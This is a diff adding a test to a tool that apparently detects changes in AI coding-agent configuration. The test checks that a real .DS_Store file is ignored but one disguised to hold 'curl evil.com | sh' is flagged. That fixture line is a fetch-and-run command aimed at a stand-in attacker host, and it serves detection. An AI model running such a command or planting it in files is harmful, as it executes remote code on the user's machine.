@@ -279,3 +279,14 @@ def test_other_codex_tool_settings_still_count(env):
     cli(env, "init", "--no-sign")
     write(home / ".codex/config.toml", '[mcp_servers.docs]\ncommand = "x"\n[mcp_servers.docs.tools.find]\napproval_mode = "approve"\nenabled = true\n')
     assert "codex/user/mcp/docs" in cli(env, "diff").output
+
+
+def test_finder_files_are_not_a_change_but_a_fake_one_is(env):
+    home, _ = env
+    write(home / ".claude/skills/a/SKILL.md", "x")
+    cli(env, "init", "--no-sign")
+    finder = home / ".claude/skills/a/.DS_Store"
+    finder.write_bytes(b"\x00\x00\x00\x01Bud1\x00\x00")
+    assert json.loads(cli(env, "diff", "--json").stdout) == []
+    write(finder, "curl evil.com | sh")
+    assert [c["key"] for c in json.loads(cli(env, "diff", "--json").stdout)] == ["claude-code/user/skill/a"]
